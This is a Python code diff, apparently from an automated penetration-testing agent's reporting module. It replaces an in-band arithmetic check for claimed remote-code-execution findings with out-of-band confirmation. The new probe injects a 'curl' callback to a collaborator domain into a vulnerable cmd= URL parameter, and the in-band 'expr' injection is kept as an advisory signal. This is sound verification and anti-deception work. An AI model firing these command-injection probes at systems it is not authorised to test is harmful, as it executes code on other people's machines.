@@ -50,56 +50,87 @@ def classify_finding(finding, attested=False):
     `attested` MUST be passed by the caller from the verifier channel, not read
     from the finding dict (which the model controls)."""
     ev = (finding.get("evidence", "") or "").strip()
-    if attested:
-        return "confirmed", "verified out-of-band by nonce re-execution"
     if not ev:
         return "false_positive", "no evidence recorded"
+    if attested:
+        return "confirmed", "verified out-of-band (target-initiated callback)"
     return "needs_review", "claimed by the agent — requires out-of-band verification"
 
 
 _CMD_PARAM = re.compile(r"(cmd=)([^&\s'\"]*)", re.IGNORECASE)
 
+# Out-of-band collaborator (e.g. interactsh / Burp Collaborator / a self-hosted
+# DNS+HTTP sink). Set AGENT_OOB_HOST to its domain and AGENT_OOB_LOG to a file it
+# appends each received interaction to. This is the ONLY sound RCE confirmation:
+# the target must initiate an outbound connection carrying a unique token, which
+# a non-executing target cannot fabricate and cannot derive from the request.
+OOB_HOST = os.environ.get("AGENT_OOB_HOST", "")
+OOB_LOG = os.environ.get("AGENT_OOB_LOG", "")
 
-def rce_probe(finding):
-    """If the finding references an exploit URL with a `cmd=` parameter, return
-    (probe_url, expected): the same URL but running `expr <a> * <b>` with random
-    factors, and the product `<a*b>` as a string.
 
-    Why a computed transform, not an echoed token: the probe is SENT to the
-    target, so a mere reflector (a page that echoes the request/URL) would
-    contain any token we supplied — reflection is not execution. Only a host that
-    actually RUNS the command produces the product of two fresh random numbers,
-    which it cannot have reflected. `expr` is a binary, so this works even when
-    the RCE uses Runtime.exec() with no shell (args split on whitespace; '*'
-    reaches expr literally and is evaluated as multiply).
+def oob_probe(finding):
+    """cmd= probe that makes the target call out to our collaborator with a
+    unique token. Returns (probe_url, token), or None if OOB isn't configured or
+    the finding has no cmd= RCE URL. Only an executing host initiates the
+    callback — reflection/derivation cannot."""
+    if not OOB_HOST:
+        return None
+    url = _rce_url(finding)
+    if not url:
+        return None
+    token = "t" + secrets.token_hex(12)
+    cmd = urllib.parse.quote(f"curl http://{token}.{OOB_HOST}/{token}")
+    return _CMD_PARAM.sub(lambda mm: mm.group(1) + cmd, url, count=1), token
 
-    Returns None when no re-testable cmd= RCE URL is present."""
+
+def oob_confirmed(token):
+    """True iff the collaborator observed an interaction carrying token — i.e.
+    the target actually executed and connected out. Read from the OOB log the
+    collaborator writes (a channel the target cannot write to)."""
+    if not OOB_LOG or not token or not os.path.exists(OOB_LOG):
+        return False
+    try:
+        return token in open(OOB_LOG, errors="ignore").read()
+    except Exception:
+        return False
+
+
+def _rce_url(finding):
     text = f"{finding.get('title','')} {finding.get('evidence','')}"
     m = re.search(r"https?://\S*cmd=\S+", text)
     if not m:
         return None
     url = m.group(0).rstrip(".,);'\"")
-    if not _CMD_PARAM.search(url):
+    return url if _CMD_PARAM.search(url) else None
+
+
+# --- in-band ADVISORY signal (NOT confirmation) ---------------------------
+# The operands are sent to the target, so the result is derivable from the
+# request — an adversarial target can fake it. This therefore NEVER yields
+# 'confirmed'; it only tells the operator "the RCE reproduced in-band, go
+# OOB-confirm". Kept because it's useful signal on a non-deceptive target.
+def rce_probe(finding):
+    """(probe_url, expected) running `expr <a> + <b>` (addition — no '*' glob
+    ambiguity between shell and exec execution). Advisory only."""
+    url = _rce_url(finding)
+    if not url:
         return None
-    a = secrets.randbelow(9000) + 1000
-    b = secrets.randbelow(9000) + 1000
-    expected = str(a * b)                       # 7–8 digit product; not in the request
-    cmd = urllib.parse.quote(f"expr {a} * {b}")
-    probe = _CMD_PARAM.sub(lambda mm: mm.group(1) + cmd, url, count=1)
-    return probe, expected
+    a = secrets.randbelow(900000) + 100000
+    b = secrets.randbelow(900000) + 100000
+    expected = str(a + b)
+    cmd = urllib.parse.quote(f"expr {a} + {b}")
+    return _CMD_PARAM.sub(lambda mm: mm.group(1) + cmd, url, count=1), expected
 
 
-def attested_by_probe(probe_url, expected, result):
-    """True only if `expected` (the product) appears in the command OUTPUT — i.e.
-    after removing any verbatim reflection of the request we sent — as a
-    standalone number. A reflector cannot produce the product, so this is real
-    execution. `result` is the trusted dispatch output of re-firing probe_url."""
-    clean = (result or "").replace(probe_url, "")
-    try:
-        clean = clean.replace(urllib.parse.unquote(probe_url), "")
-    except Exception:
-        pass
-    return re.search(rf"(?<!\d){re.escape(expected)}(?!\d)", clean) is not None
+def inband_rce_signal(probe_url, expected, result):
+    """Advisory: True if the computed result appears in command-output position
+    (reflected request stripped across encodings first). Not proof of execution
+    against an adversarial target — never promote to 'confirmed' on this alone."""
+    clean = result or ""
+    for form in (probe_url, urllib.parse.unquote(probe_url), urllib.parse.quote(probe_url)):
+        clean = clean.replace(form, "")
+    # require it on a line boundary (expr's output line), not just anywhere
+    return re.search(rf"(?m)^\s*{re.escape(expected)}\s*$", clean) is not None
 
 
 def generate_report(findings, target, mode, persist=True, attested_idx=frozenset()):
